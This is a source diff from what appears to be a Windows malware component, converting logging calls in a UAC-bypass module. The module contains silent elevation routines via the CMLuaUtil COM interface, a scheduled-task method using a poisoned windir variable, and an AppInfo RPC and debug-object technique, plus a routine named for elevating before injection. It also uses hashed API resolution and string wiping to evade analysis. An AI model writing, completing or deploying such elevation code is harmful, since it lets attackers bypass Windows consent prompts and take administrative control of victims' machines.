@@ -119,9 +119,10 @@ bool TryConsentElevation(const wchar_t* executablePath, DWORD baseline) {
 
     if (!ShellExecuteExW(&executeInfo)) {
         const DWORD error = GetLastError();
-        CryptoDiagLog(
-            "stage=uac_method method=consent result=failed error=%lu",
-            error);
+        DEBUG_ERROR(
+            "stage=uac_method method=consent result=failed error=",
+            error,
+            '\n');
         return false;
     }
 
@@ -130,9 +131,10 @@ bool TryConsentElevation(const wchar_t* executablePath, DWORD baseline) {
     }
 
     const bool confirmed = WaitForNewInstance(executablePath, baseline, 20000);
-    CryptoDiagLog(
-        "stage=uac_method method=consent result=%s",
-        confirmed ? "ok" : "no_child");
+    DEBUG_LOG(
+        "stage=uac_method method=consent result=",
+        confirmed ? "ok" : "no_child",
+        '\n');
     return confirmed;
 }
 
@@ -501,7 +503,7 @@ bool TryCmluaElevation(const wchar_t* executablePath, const wchar_t* parameters)
 
     const auto coGetObject = Api<decltype(&CoGetObject)>(H_CoGetObject);
     if (coGetObject == nullptr) {
-        CryptoDiagLog("stage=uac_method method=41 result=api_missing");
+        DEBUG_ERROR("stage=uac_method method=41 result=api_missing\n");
         return false;
     }
 
@@ -511,13 +513,13 @@ bool TryCmluaElevation(const wchar_t* executablePath, const wchar_t* parameters)
     const auto getSystemDirectory =
         Api<decltype(&GetSystemDirectoryW)>(H_GetSystemDirectoryW);
     if (getSystemDirectory == nullptr) {
-        CryptoDiagLog("stage=uac_method method=41 result=api_missing");
+        DEBUG_ERROR("stage=uac_method method=41 result=api_missing\n");
         return false;
     }
 
     wchar_t systemDirectory[MAX_PATH]{};
     if (getSystemDirectory(systemDirectory, static_cast<UINT>(std::size(systemDirectory))) == 0) {
-        CryptoDiagLog("stage=uac_method method=41 result=system_dir_failed");
+        DEBUG_ERROR("stage=uac_method method=41 result=system_dir_failed\n");
         return false;
     }
 
@@ -552,8 +554,10 @@ bool TryCmluaElevation(const wchar_t* executablePath, const wchar_t* parameters)
 
     if (FAILED(bindResult) || utility == nullptr) {
         RestoreProcessImage();
-        CryptoDiagLog("stage=uac_method method=41 phase=bind result=failed hr=0x%08lX",
-            static_cast<unsigned long>(bindResult));
+        DEBUG_ERROR(
+            "stage=uac_method method=41 phase=bind result=failed hr=",
+            static_cast<unsigned long>(bindResult),
+            '\n');
         return false;
     }
 
@@ -572,9 +576,12 @@ bool TryCmluaElevation(const wchar_t* executablePath, const wchar_t* parameters)
     SecureWipe(commandProcessor);
     SecureWipe(commandLine);
 
-    CryptoDiagLog("stage=uac_method method=41 phase=shell_exec result=%s hr=0x%08lX",
+    DEBUG_LOG(
+        "stage=uac_method method=41 phase=shell_exec result=",
         SUCCEEDED(launchResult) ? "ok" : "failed",
-        static_cast<unsigned long>(launchResult));
+        " hr=",
+        static_cast<unsigned long>(launchResult),
+        '\n');
     return SUCCEEDED(launchResult);
 }
 
@@ -607,7 +614,7 @@ bool TryTaskSchedulerElevation(const wchar_t* payloadCommand) {
         sysAllocString == nullptr ||
         sysFreeString == nullptr ||
         sleep == nullptr) {
-        CryptoDiagLog("stage=uac_method method=34 result=api_missing");
+        DEBUG_ERROR("stage=uac_method method=34 result=api_missing\n");
         return false;
     }
 
@@ -777,8 +784,10 @@ bool TryTaskSchedulerElevation(const wchar_t* payloadCommand) {
     SecureWipe(taskDisplayName);
     SecureWipe(poisonedWindir);
     SecureWipe(originalWindir);
-    CryptoDiagLog("stage=uac_method method=34 result=%s",
-        succeeded ? "ok" : "failed");
+    DEBUG_LOG(
+        "stage=uac_method method=34 result=",
+        succeeded ? "ok" : "failed",
+        '\n');
     return succeeded;
 }
 
@@ -808,7 +817,7 @@ NTSTATUS CreateAppInfoBinding(RPC_BINDING_HANDLE* bindingHandle) {
         localAlloc == nullptr ||
         localFree == nullptr ||
         createWellKnownSid == nullptr) {
-        CryptoDiagLog("stage=uac_method method=59 result=api_missing");
+        DEBUG_ERROR("stage=uac_method method=59 result=api_missing\n");
         return RPC_S_OUT_OF_MEMORY;
     }
 
@@ -1103,7 +1112,7 @@ bool TryAppInfoElevation(wchar_t* payloadCommandLine) {
         duplicateObject == nullptr ||
         setThreadDebugObject == nullptr ||
         getCurrentProcess == nullptr) {
-        CryptoDiagLog("stage=uac_method method=59 result=api_missing");
+        DEBUG_ERROR("stage=uac_method method=59 result=api_missing\n");
         return false;
     }
 
@@ -1231,8 +1240,10 @@ cleanup:
     SecureWipe(systemDirectory);
     SecureWipe(victimPath);
     SecureWipe(victimName);
-    CryptoDiagLog("stage=uac_method method=59 result=%s",
-        succeeded ? "ok" : "failed");
+    DEBUG_LOG(
+        "stage=uac_method method=59 result=",
+        succeeded ? "ok" : "failed",
+        '\n');
     return succeeded;
 }
 
@@ -1267,13 +1278,18 @@ ElevationResult EnsureElevatedForInjection(const wchar_t* forwardedParameters) {
     const TOKEN_ELEVATION_TYPE elevationType = QueryElevationType();
     const DWORD enableLua = QueryPolicyDword(kEnableLuaValue, 1);
     const DWORD consent = QueryPolicyDword(kConsentValue, kConsentDefault);
-    CryptoDiagLog(
-        "stage=elevation_begin elevated=%d type=%d lua=%lu consent=%lu forced=%lu",
+    DEBUG_LOG(
+        "stage=elevation_begin elevated=",
         elevated ? 1 : 0,
+        " type=",
         static_cast<int>(elevationType),
+        " lua=",
         enableLua,
+        " consent=",
         consent,
-        forcedMethod);
+        " forced=",
+        forcedMethod,
+        '\n');
 
     if (elevated) {
         return ElevationResult::AlreadyElevated;
@@ -1318,7 +1334,7 @@ ElevationResult EnsureElevatedForInjection(const wchar_t* forwardedParameters) {
     }
 
     const DWORD build = QueryBuildNumber();
-    CryptoDiagLog("stage=build number=%lu", build);
+    DEBUG_LOG("stage=build number=", build, '\n');
 
     const auto coInitialize =
         Api<decltype(&CoInitializeEx)>(H_CoInitializeEx);
@@ -1345,7 +1361,7 @@ ElevationResult EnsureElevatedForInjection(const wchar_t* forwardedParameters) {
         relaunched = TryAppInfoElevation(handoffCommandLine);
 #else
     } else if (forcedMethod == 59) {
-        CryptoDiagLog("stage=uac_method method=59 result=unsupported");
+        DEBUG_ERROR("stage=uac_method method=59 result=unsupported\n");
 #endif
     } else {
         // Silent carriers only, task engine first: the CMLuaUtil bind is the
@@ -1364,7 +1380,10 @@ ElevationResult EnsureElevatedForInjection(const wchar_t* forwardedParameters) {
 
     if (relaunched) {
         const bool confirmed = WaitForNewInstance(executablePath, instancesBefore, 15000);
-        CryptoDiagLog("stage=elevation_verify result=%s", confirmed ? "ok" : "no_child");
+        DEBUG_LOG(
+            "stage=elevation_verify result=",
+            confirmed ? "ok" : "no_child",
+            '\n');
         relaunched = confirmed;
     }
 
@@ -1375,7 +1394,9 @@ ElevationResult EnsureElevatedForInjection(const wchar_t* forwardedParameters) {
     SecureWipe(executablePath);
     SecureWipe(quotedCommandLine);
     SecureWipe(elevationParameters);
-    CryptoDiagLog("stage=elevation_end result=%s",
-        relaunched ? "relaunched" : "failed");
+    DEBUG_LOG(
+        "stage=elevation_end result=",
+        relaunched ? "relaunched" : "failed",
+        '\n');
     return relaunched ? ElevationResult::RelaunchedElevated : ElevationResult::Failed;
 }
